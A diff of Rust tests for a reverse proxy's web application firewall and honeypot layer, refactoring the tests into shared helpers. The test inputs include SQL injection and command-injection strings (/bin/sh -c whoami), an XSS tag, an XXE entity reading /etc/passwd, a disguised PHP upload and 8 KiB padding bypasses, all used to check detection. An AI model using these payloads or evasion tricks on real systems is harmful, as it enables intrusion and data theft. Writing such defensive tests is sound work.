     // (4) High-score attack (SQLi + RCE >= 20) blocked with 403 immediately.
-    let r_blk = send_raw(
-        "GET /api/run?id=1'+UNION+SELECT+1,2--&cmd=x;/bin/sh+-c+whoami HTTP/1.1\r\nHost: api.example.test\r\nX-Forwarded-For: 203.0.113.201\r\nConnection: close\r\n\r\n".into()
-    ).await;
+    let r_blk = proxy
+        .send_raw("GET /api/run?id=1'+UNION+SELECT+1,2--&cmd=x;/bin/sh+-c+whoami HTTP/1.1\r\nHost: api.example.test\r\nX-Forwarded-For: 203.0.113.201\r\nConnection: close\r\n\r\n")
+        .await;
     assert!(
         r_blk.contains("403 Forbidden"),
         "expected 403 block: {r_blk}"
     );
 
     // (5) Tarpit decoy drips body cleanly and releases tarpit permit on completion.
-    let r_tp = send_raw(
-        "GET /wp-login.php HTTP/1.1\r\nHost: api.example.test\r\nX-Forwarded-For: 203.0.113.202\r\nConnection: close\r\n\r\n".into()
-    ).await;
+    let r_tp = proxy
+        .send_raw("GET /wp-login.php HTTP/1.1\r\nHost: api.example.test\r\nX-Forwarded-For: 203.0.113.202\r\nConnection: close\r\n\r\n")
+        .await;
     assert!(r_tp.contains("200 OK"), "tarpit response: {r_tp}");
     assert!(r_tp.contains(&"a".repeat(96)));
-    assert_eq!(shared.tarpits.active_count(), 0);
+    assert_eq!(proxy.shared.tarpits.active_count(), 0);
 
-    let _ = tx.send(true);
-    let _ = srv.await;
+    proxy.shutdown().await;
 }
 
 #[test]
@@ -1842,10 +1622,6 @@ fn bench_defense_hot_paths() {
 
 use crate::prop_tests::{Shrink, cases, forall};
 
-fn dyn_obj(val: Value) -> Arc<DynamicObject> {
-    Arc::new(serde_json::from_value(val).unwrap())
-}
-
 #[test]
 fn prop_bug1_cross_ns_backend_refs_never_hijacked() {
     #[derive(Clone, Debug)]
@@ -1892,42 +1668,8 @@ fn prop_bug1_cross_ns_backend_refs_never_hijacked() {
             cross_grant: rng.bool(),
         },
         |c| {
-            let options = Options {
-                namespace: c.gw_ns.clone(),
-                name: "main".into(),
-                namespaces: vec![],
-                publish_namespace: c.gw_ns.clone(),
-                publish_service: "edge".into(),
-                identity: "pod-1".into(),
-                http_port: 80,
-                https_port: 443,
-                identity_policy: Default::default(),
-                cache_zone: None,
-                upload_temp_dir: None,
-                artifact_policy: Default::default(),
-            };
-            let mut res = Resources::new();
-            res.insert(
-                "GatewayClass".into(),
-                vec![dyn_obj(json!({
-                    "apiVersion": "gateway.networking.k8s.io/v1",
-                    "kind": "GatewayClass",
-                    "metadata": {"name": "edge"},
-                    "spec": {"controllerName": crate::gateway::CONTROLLER}
-                }))],
-            );
-            res.insert(
-                "Gateway".into(),
-                vec![dyn_obj(json!({
-                    "apiVersion": "gateway.networking.k8s.io/v1",
-                    "kind": "Gateway",
-                    "metadata": {"name": "main", "namespace": c.gw_ns, "uid": "gw-1"},
-                    "spec": {
-                        "gatewayClassName": "edge",
-                        "listeners": [{"name": "http", "protocol": "HTTP", "port": 80, "allowedRoutes": {"namespaces": {"from": "All"}}}]
-                    }
-                }))],
-            );
+            let options = k8s_options(&c.gw_ns, "main", 80);
+            let mut res = k8s_gateway_base(&c.gw_ns, "main", 80);
             res.insert(
                 "HTTPRoute".into(),
                 vec![dyn_obj(json!({
@@ -1942,25 +1684,42 @@ fn prop_bug1_cross_ns_backend_refs_never_hijacked() {
                 }))],
             );
             // Same-named Services in BOTH gw_ns (10.1.0.1) and rt_ns (10.2.0.2).
-            res.insert(
-                "Service".into(),
-                vec![
-                    dyn_obj(json!({"apiVersion": "v1", "kind": "Service", "metadata": {"name": "app", "namespace": c.rt_ns}, "spec": {"ports": [{"port": 8080, "protocol": "TCP"}]}})),
-                    dyn_obj(json!({"apiVersion": "v1", "kind": "Service", "metadata": {"name": c.hp_svc, "namespace": c.gw_ns}, "spec": {"ports": [{"port": c.hp_port, "protocol": "TCP"}]}})),
-                    dyn_obj(json!({"apiVersion": "v1", "kind": "Service", "metadata": {"name": c.hp_svc, "namespace": c.rt_ns}, "spec": {"ports": [{"port": c.hp_port, "protocol": "TCP"}]}})),
-                    dyn_obj(json!({"apiVersion": "v1", "kind": "Service", "metadata": {"name": c.fm_svc, "namespace": c.gw_ns}, "spec": {"ports": [{"port": c.fm_port, "protocol": "TCP"}]}})),
-                    dyn_obj(json!({"apiVersion": "v1", "kind": "Service", "metadata": {"name": c.fm_svc, "namespace": c.rt_ns}, "spec": {"ports": [{"port": c.fm_port, "protocol": "TCP"}]}})),
-                ],
+            k8s_add_service(&mut res, &c.rt_ns, "app", "svc-app", 8080, 8080, "10.0.0.1");
+            k8s_add_service(
+                &mut res,
+                &c.gw_ns,
+                &c.hp_svc,
+                "svc-hp-gw",
+                c.hp_port,
+                c.hp_port,
+                "10.1.0.1",
             );
-            res.insert(
-                "EndpointSlice".into(),
-                vec![
-                    dyn_obj(json!({"apiVersion": "discovery.k8s.io/v1", "kind": "EndpointSlice", "metadata": {"name": "app-1", "namespace": c.rt_ns, "labels": {"kubernetes.io/service-name": "app"}}, "addressType": "IPv4", "ports": [{"port": 8080, "protocol": "TCP"}], "endpoints": [{"addresses": ["10.0.0.1"], "conditions": {"ready": true}}]})),
-                    dyn_obj(json!({"apiVersion": "discovery.k8s.io/v1", "kind": "EndpointSlice", "metadata": {"name": "hp-gw", "namespace": c.gw_ns, "labels": {"kubernetes.io/service-name": c.hp_svc}}, "addressType": "IPv4", "ports": [{"port": c.hp_port, "protocol": "TCP"}], "endpoints": [{"addresses": ["10.1.0.1"], "conditions": {"ready": true}}]})),
-                    dyn_obj(json!({"apiVersion": "discovery.k8s.io/v1", "kind": "EndpointSlice", "metadata": {"name": "hp-rt", "namespace": c.rt_ns, "labels": {"kubernetes.io/service-name": c.hp_svc}}, "addressType": "IPv4", "ports": [{"port": c.hp_port, "protocol": "TCP"}], "endpoints": [{"addresses": ["10.2.0.2"], "conditions": {"ready": true}}]})),
-                    dyn_obj(json!({"apiVersion": "discovery.k8s.io/v1", "kind": "EndpointSlice", "metadata": {"name": "fm-gw", "namespace": c.gw_ns, "labels": {"kubernetes.io/service-name": c.fm_svc}}, "addressType": "IPv4", "ports": [{"port": c.fm_port, "protocol": "TCP"}], "endpoints": [{"addresses": ["10.1.0.9"], "conditions": {"ready": true}}]})),
-                    dyn_obj(json!({"apiVersion": "discovery.k8s.io/v1", "kind": "EndpointSlice", "metadata": {"name": "fm-rt", "namespace": c.rt_ns, "labels": {"kubernetes.io/service-name": c.fm_svc}}, "addressType": "IPv4", "ports": [{"port": c.fm_port, "protocol": "TCP"}], "endpoints": [{"addresses": ["10.2.0.9"], "conditions": {"ready": true}}]})),
-                ],
+            k8s_add_service(
+                &mut res,
+                &c.rt_ns,
+                &c.hp_svc,
+                "svc-hp-rt",
+                c.hp_port,
+                c.hp_port,
+                "10.2.0.2",
+            );
+            k8s_add_service(
+                &mut res,
+                &c.gw_ns,
+                &c.fm_svc,
+                "svc-fm-gw",
+                c.fm_port,
+                c.fm_port,
+                "10.1.0.9",
+            );
+            k8s_add_service(
+                &mut res,
+                &c.rt_ns,
+                &c.fm_svc,
+                "svc-fm-rt",
+                c.fm_port,
+                c.fm_port,
+                "10.2.0.9",
             );
             // Gateway SecurityPolicy omits `namespace` (meaning gw_ns); Route SecurityPolicy overrides taint scope only.
             res.insert(
@@ -1988,15 +1747,10 @@ fn prop_bug1_cross_ns_backend_refs_never_hijacked() {
                     })),
                 ],
             );
-            let gw_l = crate::model::Listener {
-                address: "0.0.0.0:8080".parse().unwrap(),
-                tls: false,
-                http2: false,
-                proxy_protocol: false,
-                proxy_trusted: vec![],
-                tls_policy: Default::default(),
-            };
-            let shared = Shared::for_test(crate::model::RuntimeSnapshot::empty(vec![gw_l]));
+            let shared =
+                Shared::for_test(crate::model::RuntimeSnapshot::empty(vec![plain_listener(
+                    "0.0.0.0:8080".parse().unwrap(),
+                )]));
             let (built, _) = build::build(&res, &options, &shared, History::default());
             let def = built.snapshot.hosts[0].routes[0]
                 .settings
@@ -3537,40 +3291,29 @@ async fn live_admin_api_taint_list_clear_xdp_unban_and_forensic_events() {
 
     // MCP read-only mode can call rgnix_defense_events and rgnix_defense_taint_list, NOT clear.
     let ro_guard = WriteGuard::default();
-    let mcp_ev = crate::script::agent::handle_mcp_message_with_guard(
-        &json!({
-            "jsonrpc": "2.0", "id": 10, "method": "tools/call",
-            "params": {
-                "name": "rgnix_defense_events",
-                "arguments": { "admin_url": admin_url, "token_file": read_file.to_str().unwrap() }
-            }
-        }),
+    let mcp_ev = mcp_call(
         &ro_guard,
-    )
-    .unwrap();
+        10,
+        "rgnix_defense_events",
+        json!({ "admin_url": admin_url, "token_file": read_file.to_str().unwrap() }),
+    );
     assert_eq!(mcp_ev["result"]["isError"], false);
 
     // MCP write-enabled mode clears the IP -> local taint removed + XDP DELETE /v1/bans dispatched.
     let rw_guard = WriteGuard::cli_default(false, None);
-    let mcp_clr = crate::script::agent::handle_mcp_message_with_guard(
-        &json!({
-            "jsonrpc": "2.0", "id": 11, "method": "tools/call",
-            "params": {
-                "name": "rgnix_defense_taint_clear",
-                "arguments": {
-                    "admin_url": admin_url,
-                    "token_file": write_file.to_str().unwrap(),
-                    "ip": "198.51.100.77",
-                    "reason": "verified false positive customer NAT"
-                }
-            }
-        }),
+    let mcp_clr = mcp_call(
         &rw_guard,
-    )
-    .unwrap();
+        11,
+        "rgnix_defense_taint_clear",
+        json!({
+            "admin_url": admin_url,
+            "token_file": write_file.to_str().unwrap(),
+            "ip": "198.51.100.77",
+            "reason": "verified false positive customer NAT"
+        }),
+    );
     assert_eq!(mcp_clr["result"]["isError"], false);
-    let clr_json: serde_json::Value =
-        serde_json::from_str(mcp_clr["result"]["content"][0]["text"].as_str().unwrap()).unwrap();
+    let clr_json = mcp_json(&mcp_clr);
     assert_eq!(clr_json["cleared"], 1);
     assert_eq!(clr_json["xdp_unban_sent"], true);
     assert!(
@@ -3602,7 +3345,7 @@ async fn live_admin_api_taint_list_clear_xdp_unban_and_forensic_events() {
 
 #[test]
 fn canary_rules_ruleset_observe_sampling_and_expires_at() {
-    use crate::defense::{evaluate, evaluate_at};
+    use crate::defense::evaluate_at;
 
     let now_u = 1_800_000_000u64;
     let exp_iso = "2027-01-15T08:00:00Z"; // > now_u (~1800000000)
@@ -3759,37 +3502,15 @@ fn canary_rules_ruleset_observe_sampling_and_expires_at() {
         .ruleset_modes
         .insert("sqli".into(), DefenseMode::Observe);
     let comp_rm = pol_rm.compile(Some("hp:80".into()), None).unwrap();
-    let sqli_v = evaluate(
+    let sqli_v = eval_once(
         &comp_rm,
-        "r1",
-        &make_req_raw(
-            "198.51.100.20",
-            "GET",
-            "/items",
-            "id=1'+UNION+SELECT+1--",
-            &[],
-            None,
-        ),
-        None,
-        &TaintTable::new(64),
-        Instant::now(),
+        &req_get("198.51.100.20", "/items", "id=1'+UNION+SELECT+1--"),
     );
     assert_eq!(sqli_v.effective_action, DefenseAction::Observe);
     assert!(sqli_v.hits.iter().any(|h| h.ruleset == "sqli"));
-    let xss_v = evaluate(
+    let xss_v = eval_once(
         &comp_rm,
-        "r1",
-        &make_req_raw(
-            "198.51.100.21",
-            "GET",
-            "/items",
-            "q=<script>alert(1)</script>",
-            &[],
-            None,
-        ),
-        None,
-        &TaintTable::new(64),
-        Instant::now(),
+        &req_get("198.51.100.21", "/items", "q=<script>alert(1)</script>"),
     );
     assert!(xss_v.effective_action.is_intervening());
 
@@ -4181,7 +3902,6 @@ fn nat_composite_taint_keys_no_xdp_ban_cidrs_and_response_feedback() {
 
 #[test]
 fn expanded_waf_json_keys_depth_overflow_multipart_upload_grpc_and_decoy_packs() {
-    use crate::defense::evaluate;
     let mut pol = full_owasp_policy(DefenseMode::Enforce);
     pol.waf.paranoia_level = 2;
     pol.deception.decoy_packs = crate::defense::deception::ALL_DECOY_PACKS
@@ -4191,21 +3911,14 @@ fn expanded_waf_json_keys_depth_overflow_multipart_upload_grpc_and_decoy_packs()
     let compiled = pol.compile(Some("hp:80".into()), None).unwrap();
 
     // 1. SQLi hidden inside a JSON object KEY (not value).
-    let json_key_req = make_req_raw(
-        "198.51.100.31",
-        "POST",
-        "/api/v1/filter",
-        "",
-        &[("content-type", "application/json")],
-        Some(br#"{"1' UNION SELECT password FROM users--": "benign"}"#),
-    );
-    let v_jk = evaluate(
+    let v_jk = eval_once(
         &compiled,
-        "r1",
-        &json_key_req,
-        None,
-        &TaintTable::new(64),
-        Instant::now(),
+        &req_post(
+            "198.51.100.31",
+            "/api/v1/filter",
+            "application/json",
+            br#"{"1' UNION SELECT password FROM users--": "benign"}"#,
+        ),
     );
     assert!(
         v_jk.hits
@@ -4217,79 +3930,45 @@ fn expanded_waf_json_keys_depth_overflow_multipart_upload_grpc_and_decoy_packs()
 
     // 2. Deeply nested JSON (> 16 levels) triggers PL2 WAF-EVASION-002 json_depth_overflow.
     let deep = format!("{}1{}", "{\"a\":".repeat(20), "}".repeat(20));
-    let deep_req = make_req_raw(
-        "198.51.100.32",
-        "POST",
-        "/api/v1/filter",
-        "",
-        &[("content-type", "application/json")],
-        Some(deep.as_bytes()),
-    );
-    let v_deep = evaluate(
+    let v_deep = eval_once(
         &compiled,
-        "r1",
-        &deep_req,
-        None,
-        &TaintTable::new(64),
-        Instant::now(),
+        &req_post(
+            "198.51.100.32",
+            "/api/v1/filter",
+            "application/json",
+            deep.as_bytes(),
+        ),
     );
     assert!(v_deep.tags.contains("json_depth_overflow"));
     assert!(v_deep.hits.iter().any(|h| h.id == "WAF-EVASION-002"));
 
     // 3. Multipart upload with dangerous double-extension & path traversal vs benign PDF.
+    let mp_ct = "multipart/form-data; boundary=b1";
     let mp_evil = b"--b1\r\nContent-Disposition: form-data; name=\"file\"; filename=\"avatar.php.jpg\"\r\nContent-Type: image/jpeg\r\n\r\n<?php echo 1; ?>\r\n--b1--\r\n";
-    let v_mp = evaluate(
+    let v_mp = eval_once(
         &compiled,
-        "r1",
-        &make_req_raw(
-            "198.51.100.33",
-            "POST",
-            "/api/upload",
-            "",
-            &[("content-type", "multipart/form-data; boundary=b1")],
-            Some(mp_evil),
-        ),
-        None,
-        &TaintTable::new(64),
-        Instant::now(),
+        &req_post("198.51.100.33", "/api/upload", mp_ct, mp_evil),
     );
     assert!(v_mp.tags.contains("upload"));
     assert!(v_mp.hits.iter().any(|h| h.id == "WAF-UPLOAD-001"));
 
     let mp_ok = b"--b1\r\nContent-Disposition: form-data; name=\"file\"; filename=\"report-2026.pdf\"\r\nContent-Type: application/pdf\r\n\r\n%PDF-1.7\r\n--b1--\r\n";
-    let v_mp_ok = evaluate(
+    let v_mp_ok = eval_once(
         &compiled,
-        "r1",
-        &make_req_raw(
-            "198.51.100.34",
-            "POST",
-            "/api/upload",
-            "",
-            &[("content-type", "multipart/form-data; boundary=b1")],
-            Some(mp_ok),
-        ),
-        None,
-        &TaintTable::new(64),
-        Instant::now(),
+        &req_post("198.51.100.34", "/api/upload", mp_ct, mp_ok),
     );
     assert_eq!(v_mp_ok.effective_action, DefenseAction::Allow);
 
     // 4. Binary application/grpc body is skipped cleanly by default (no binary protobuf FP).
     let grpc_bin = b"\x00\x00\x00\x00\x12\x0a\x10' OR 1=1--<script>";
-    let v_grpc = evaluate(
+    let v_grpc = eval_once(
         &compiled,
-        "r1",
-        &make_req_raw(
+        &req_post(
             "198.51.100.35",
-            "POST",
             "/orders.v1.OrderService/GetOrder",
-            "",
-            &[("content-type", "application/grpc")],
-            Some(grpc_bin),
+            "application/grpc",
+            grpc_bin,
         ),
-        None,
-        &TaintTable::new(64),
-        Instant::now(),
     );
     assert_eq!(v_grpc.effective_action, DefenseAction::Allow);
 
@@ -4301,14 +3980,7 @@ fn expanded_waf_json_keys_depth_overflow_multipart_upload_grpc_and_decoy_packs()
         "/wp-login.php",
         "/actuator/env",
     ] {
-        let v = evaluate(
-            &compiled,
-            "r1",
-            &make_req_raw("198.51.100.40", "GET", path, "", &[], None),
-            None,
-            &TaintTable::new(64),
-            Instant::now(),
-        );
+        let v = eval_once(&compiled, &req_get("198.51.100.40", path, ""));
         assert_eq!(
             v.effective_action,
             DefenseAction::Decoy,
@@ -4865,67 +4537,36 @@ async fn round2_live_honeypot_cache_isolation_tunnel_reject_and_forensic_mirror(
     use tokio::io::{AsyncReadExt, AsyncWriteExt};
 
     // 1. Production backend with cacheable 200 responses and a hit counter.
-    let prod_up = tokio::net::TcpListener::bind("127.0.0.1:0").await.unwrap();
-    let prod_addr = prod_up.local_addr().unwrap();
     let prod_hits = Arc::new(std::sync::atomic::AtomicUsize::new(0));
     let prod_hits_bg = prod_hits.clone();
-    tokio::spawn(async move {
-        while let Ok((mut s, _)) = prod_up.accept().await {
-            let hits = prod_hits_bg.clone();
-            tokio::spawn(async move {
-                let mut buf = [0u8; 2048];
-                let _ = s.read(&mut buf).await;
-                let n = hits.fetch_add(1, std::sync::atomic::Ordering::SeqCst) + 1;
-                let body = format!("PROD_VAL_{n}");
-                let resp = format!(
-                    "HTTP/1.1 200 OK\r\nCache-Control: public, max-age=300\r\nContent-Length: {}\r\nConnection: close\r\n\r\n{body}",
-                    body.len()
-                );
-                let _ = s.write_all(resp.as_bytes()).await;
-            });
-        }
-    });
+    let prod_addr = spawn_http_responder(move |_| {
+        let n = prod_hits_bg.fetch_add(1, std::sync::atomic::Ordering::SeqCst) + 1;
+        http_reply(
+            "200 OK",
+            "Cache-Control: public, max-age=300\r\n",
+            &format!("PROD_VAL_{n}"),
+        )
+    })
+    .await;
 
     // 2. Honeypot backend also emitting Cache-Control: public, max-age=300 to prove cache poisoning is blocked.
-    let hp_up = tokio::net::TcpListener::bind("127.0.0.1:0").await.unwrap();
-    let hp_addr = hp_up.local_addr().unwrap();
-    tokio::spawn(async move {
-        while let Ok((mut s, _)) = hp_up.accept().await {
-            tokio::spawn(async move {
-                let mut buf = [0u8; 2048];
-                let _ = s.read(&mut buf).await;
-                let body = "HONEYPOT_POISON_DATA";
-                let resp = format!(
-                    "HTTP/1.1 200 OK\r\nCache-Control: public, max-age=300\r\nContent-Length: {}\r\nConnection: close\r\n\r\n{body}",
-                    body.len()
-                );
-                let _ = s.write_all(resp.as_bytes()).await;
-            });
-        }
-    });
+    let hp_addr = spawn_http_responder(|_| {
+        http_reply(
+            "200 OK",
+            "Cache-Control: public, max-age=300\r\n",
+            "HONEYPOT_POISON_DATA",
+        )
+    })
+    .await;
 
     // 3. Forensic mirror collector (must receive POST attack even when experiment MirrorGuard only allows GET).
-    let fm_up = tokio::net::TcpListener::bind("127.0.0.1:0").await.unwrap();
-    let fm_addr = fm_up.local_addr().unwrap();
     let fm_seen: Arc<std::sync::Mutex<Vec<String>>> = Arc::new(std::sync::Mutex::new(Vec::new()));
     let fm_seen_bg = fm_seen.clone();
-    tokio::spawn(async move {
-        while let Ok((mut s, _)) = fm_up.accept().await {
-            let seen = fm_seen_bg.clone();
-            tokio::spawn(async move {
-                let mut buf = [0u8; 4096];
-                let n = s.read(&mut buf).await.unwrap_or(0);
-                seen.lock()
-                    .unwrap()
-                    .push(String::from_utf8_lossy(&buf[..n]).into_owned());
-                let _ = s
-                    .write_all(
-                        b"HTTP/1.1 200 OK\r\nContent-Length: 2\r\nConnection: close\r\n\r\nOK",
-                    )
-                    .await;
-            });
-        }
-    });
+    let fm_addr = spawn_http_responder(move |req| {
+        fm_seen_bg.lock().unwrap().push(req);
+        http_reply("200 OK", "", "OK")
+    })
+    .await;
 
     // Build standalone config with parent + child defense policies (verifies R2-SEC-5 multi-file watch)
     // and an active proxy_cache zone.
@@ -4949,16 +4590,11 @@ async fn round2_live_honeypot_cache_isolation_tunnel_reject_and_forensic_mirror(
         score: 6,
         severity: Severity::Medium,
         case_insensitive: true,
-        action: None,
-        mode: None,
-        sample_percent: 100,
-        expires_at: None,
+        ..Default::default()
     });
     std::fs::write(&rt_pol_path, serde_json::to_string_pretty(&rt_pol).unwrap()).unwrap();
 
-    let sock = std::net::TcpListener::bind("127.0.0.1:0").unwrap();
-    sock.set_nonblocking(true).unwrap();
-    let proxy_addr = sock.local_addr().unwrap();
+    let (sock, proxy_addr, _) = TestProxy::bind_sock();
 
     let conf_path = dir.path().join("rgnix.conf");
     let conf = format!(
@@ -5009,41 +4645,19 @@ http {{
         allowed_methods: vec!["GET".into()],
         ..Default::default()
     });
-    snap.reindex();
 
     let listener_cfg = snap.listeners[0].clone();
-    let shared = Shared::for_test(snap);
-    let (tx, rx) = tokio::sync::watch::channel(false);
-    let listener =
-        crate::proxy::hyper::Listener::for_test_bound(shared.clone(), listener_cfg, sock);
-    let srv = tokio::spawn(async move {
-        use crate::runtime::BackgroundService;
-        listener.start(rx).await;
-    });
-    for _ in 0..40 {
-        if tokio::net::TcpStream::connect(proxy_addr).await.is_ok() {
-            break;
-        }
-        tokio::time::sleep(Duration::from_millis(15)).await;
-    }
-
-    let send_raw = |raw: String| async move {
-        let mut s = tokio::net::TcpStream::connect(proxy_addr).await.unwrap();
-        s.write_all(raw.as_bytes()).await.unwrap();
-        let mut out = Vec::new();
-        s.read_to_end(&mut out).await.unwrap();
-        String::from_utf8_lossy(&out).into_owned()
-    };
+    let proxy = TestProxy::start(snap, listener_cfg, sock).await;
 
     // R2-CRIT-1a: Trap attacker via /.env decoy, then attacker requests /cached-item -> honeypot MUST NOT poison cache.
-    let r_decoy = send_raw(
-        "GET /.env HTTP/1.1\r\nHost: cache.example.test\r\nX-Forwarded-For: 198.51.100.77\r\nConnection: close\r\n\r\n".into(),
-    ).await;
+    let r_decoy = proxy
+        .send_raw("GET /.env HTTP/1.1\r\nHost: cache.example.test\r\nX-Forwarded-For: 198.51.100.77\r\nConnection: close\r\n\r\n")
+        .await;
     assert!(r_decoy.contains("200 OK"), "decoy reply: {r_decoy}");
 
-    let r_atk1 = send_raw(
-        "GET /cached-item HTTP/1.1\r\nHost: cache.example.test\r\nX-Forwarded-For: 198.51.100.77\r\nConnection: close\r\n\r\n".into(),
-    ).await;
+    let r_atk1 = proxy
+        .send_raw("GET /cached-item HTTP/1.1\r\nHost: cache.example.test\r\nX-Forwarded-For: 198.51.100.77\r\nConnection: close\r\n\r\n")
+        .await;
     assert!(
         r_atk1.contains("HONEYPOT_POISON_DATA"),
         "trapped attacker must divert to honeypot: {r_atk1}"
@@ -5051,9 +4665,9 @@ http {{
     assert_eq!(prod_hits.load(std::sync::atomic::Ordering::SeqCst), 0);
 
     // Benign user requests /cached-item -> MUST get fresh PROD_VAL_1 (not poisoned honeypot cache entry!).
-    let r_ben1 = send_raw(
-        "GET /cached-item HTTP/1.1\r\nHost: cache.example.test\r\nX-Forwarded-For: 198.51.100.88\r\nConnection: close\r\n\r\n".into(),
-    ).await;
+    let r_ben1 = proxy
+        .send_raw("GET /cached-item HTTP/1.1\r\nHost: cache.example.test\r\nX-Forwarded-For: 198.51.100.88\r\nConnection: close\r\n\r\n")
+        .await;
     assert!(
         r_ben1.contains("PROD_VAL_1"),
         "benign user must NOT receive poisoned honeypot response: {r_ben1}"
@@ -5061,9 +4675,9 @@ http {{
     assert_eq!(prod_hits.load(std::sync::atomic::Ordering::SeqCst), 1);
 
     // Second benign user gets cache HIT (prod_hits remains 1).
-    let r_ben2 = send_raw(
-        "GET /cached-item HTTP/1.1\r\nHost: cache.example.test\r\nX-Forwarded-For: 198.51.100.89\r\nConnection: close\r\n\r\n".into(),
-    ).await;
+    let r_ben2 = proxy
+        .send_raw("GET /cached-item HTTP/1.1\r\nHost: cache.example.test\r\nX-Forwarded-For: 198.51.100.89\r\nConnection: close\r\n\r\n")
+        .await;
     assert!(
         r_ben2.contains("PROD_VAL_1"),
         "expected cached prod: {r_ben2}"
@@ -5075,22 +4689,22 @@ http {{
     );
 
     // R2-CRIT-1b: Now that cache is warm, trapped attacker requesting /cached-item MUST still get honeypot, NOT cached PROD_VAL_1!
-    let r_atk2 = send_raw(
-        "GET /cached-item HTTP/1.1\r\nHost: cache.example.test\r\nX-Forwarded-For: 198.51.100.77\r\nConnection: close\r\n\r\n".into(),
-    ).await;
+    let r_atk2 = proxy
+        .send_raw("GET /cached-item HTTP/1.1\r\nHost: cache.example.test\r\nX-Forwarded-For: 198.51.100.77\r\nConnection: close\r\n\r\n")
+        .await;
     assert!(
         r_atk2.contains("HONEYPOT_POISON_DATA"),
         "trapped attacker must bypass warm production cache: {r_atk2}"
     );
 
     // R2-CRIT-1c: Trapped attacker sending POST /cached-item MUST NOT invalidate production cache!
-    let r_atk_post = send_raw(
-        "POST /cached-item HTTP/1.1\r\nHost: cache.example.test\r\nX-Forwarded-For: 198.51.100.77\r\nContent-Length: 4\r\nConnection: close\r\n\r\nping".into(),
-    ).await;
+    let r_atk_post = proxy
+        .send_raw("POST /cached-item HTTP/1.1\r\nHost: cache.example.test\r\nX-Forwarded-For: 198.51.100.77\r\nContent-Length: 4\r\nConnection: close\r\n\r\nping")
+        .await;
     assert!(r_atk_post.contains("HONEYPOT_POISON_DATA"));
-    let r_ben3 = send_raw(
-        "GET /cached-item HTTP/1.1\r\nHost: cache.example.test\r\nX-Forwarded-For: 198.51.100.89\r\nConnection: close\r\n\r\n".into(),
-    ).await;
+    let r_ben3 = proxy
+        .send_raw("GET /cached-item HTTP/1.1\r\nHost: cache.example.test\r\nX-Forwarded-For: 198.51.100.89\r\nConnection: close\r\n\r\n")
+        .await;
     assert!(r_ben3.contains("PROD_VAL_1"));
     assert_eq!(
         prod_hits.load(std::sync::atomic::Ordering::SeqCst),
@@ -5119,9 +4733,9 @@ http {{
     );
 
     // R2-CRIT-2: L1 forensic mirror MUST fire on a POST attack even though experiment MirrorGuard restricts to ["GET"].
-    let r_fm = send_raw(
-        "POST /submit HTTP/1.1\r\nHost: cache.example.test\r\nX-Forwarded-For: 198.51.100.90\r\nX-Probe: trigger-forensic\r\nContent-Type: text/plain\r\nContent-Length: 11\r\nConnection: close\r\n\r\nhello-probe".into(),
-    ).await;
+    let r_fm = proxy
+        .send_raw("POST /submit HTTP/1.1\r\nHost: cache.example.test\r\nX-Forwarded-For: 198.51.100.90\r\nX-Probe: trigger-forensic\r\nContent-Type: text/plain\r\nContent-Length: 11\r\nConnection: close\r\n\r\nhello-probe")
+        .await;
     assert!(
         r_fm.contains("200 OK"),
         "L1 forensic POST pass-through: {r_fm}"
@@ -5147,8 +4761,7 @@ http {{
         "unexpected forensic mirror payload: {mirrored}"
     );
 
-    let _ = tx.send(true);
-    let _ = srv.await;
+    proxy.shutdown().await;
 }
 
 #[tokio::test]
@@ -5227,14 +4840,6 @@ async fn round2_waf_bypasses_simulator_fallback_untaint_feedback_and_gossip_rate
             .unwrap();
 
         let listener_addr: std::net::SocketAddr = "127.0.0.1:18080".parse().unwrap();
-        let listener_cfg = Listener {
-            address: listener_addr,
-            tls: false,
-            http2: false,
-            proxy_protocol: false,
-            proxy_trusted: vec![],
-            tls_policy: Default::default(),
-        };
         let route = Arc::new(Route {
             metrics: Default::default(),
             id: "sim/r1".into(),
@@ -5254,18 +4859,16 @@ async fn round2_waf_bypasses_simulator_fallback_untaint_feedback_and_gossip_rate
             plugin_config: None,
             allowed_backends: BTreeMap::new(),
         });
-        let mut snap = RuntimeSnapshot::empty(vec![listener_cfg]);
+        let mut snap = RuntimeSnapshot::empty(vec![plain_listener(listener_addr)]);
         snap.backends.insert(
             "prod".into(),
-            Arc::new(Backend::new(
-                vec![Endpoint {
-                    address: "127.0.0.1:19999".parse().unwrap(),
-                    weight: 1,
-                }],
-                false,
-                "prod".into(),
-                "prod:80".into(),
-            )),
+            mk_backend(
+                "127.0.0.1:19999".parse().unwrap(),
+                "prod",
+                "prod:80",
+                None,
+                None,
+            ),
         );
         snap.hosts.push(VirtualHost {
             listener: listener_addr,
@@ -5529,13 +5132,11 @@ fn round3_waf_bypasses_padding_multipart_formkey_dupua_and_forensic_redaction() 
     // 1. R3-CRIT-1: >8 KiB padding bypasses across Form, Raw XML, Boundary-Straddling Raw, Cookie, and Query.
     let pad9k = "A".repeat(9000);
     let form_pad = format!("a={pad9k}&id=1'+UNION+SELECT+password+FROM+users--");
-    let v_form_pad = eval_one(&make_req_raw(
+    let v_form_pad = eval_one(&req_post(
         "198.51.100.1",
-        "POST",
         "/api/submit",
-        "",
-        &[("content-type", "application/x-www-form-urlencoded")],
-        Some(form_pad.as_bytes()),
+        "application/x-www-form-urlencoded",
+        form_pad.as_bytes(),
     ));
     assert!(
         v_form_pad.request_score >= 8,
@@ -5545,13 +5146,11 @@ fn round3_waf_bypasses_padding_multipart_formkey_dupua_and_forensic_redaction() 
     let xml_pad = format!(
         "<!-- {pad9k} --><!DOCTYPE foo [<!ENTITY xxe SYSTEM \"file:///etc/passwd\">]><r>&xxe;</r>"
     );
-    let v_xml_pad = eval_one(&make_req_raw(
+    let v_xml_pad = eval_one(&req_post(
         "198.51.100.2",
-        "POST",
         "/api/xml",
-        "",
-        &[("content-type", "application/xml")],
-        Some(xml_pad.as_bytes()),
+        "application/xml",
+        xml_pad.as_bytes(),
     ));
     assert!(
         v_xml_pad.request_score >= 6,
@@ -5559,13 +5158,11 @@ fn round3_waf_bypasses_padding_multipart_formkey_dupua_and_forensic_redaction() 
     );
 
     let boundary_straddle = format!("{}1' UNION SELECT password FROM users--", "A".repeat(8180));
-    let v_straddle = eval_one(&make_req_raw(
+    let v_straddle = eval_one(&req_post(
         "198.51.100.3",
-        "POST",
         "/api/raw",
-        "",
-        &[("content-type", "text/plain")],
-        Some(boundary_straddle.as_bytes()),
+        "text/plain",
+        boundary_straddle.as_bytes(),
     ));
     assert!(
         v_straddle.request_score >= 8,
@@ -5587,71 +5184,37 @@ fn round3_waf_bypasses_padding_multipart_formkey_dupua_and_forensic_redaction() 
     );
 
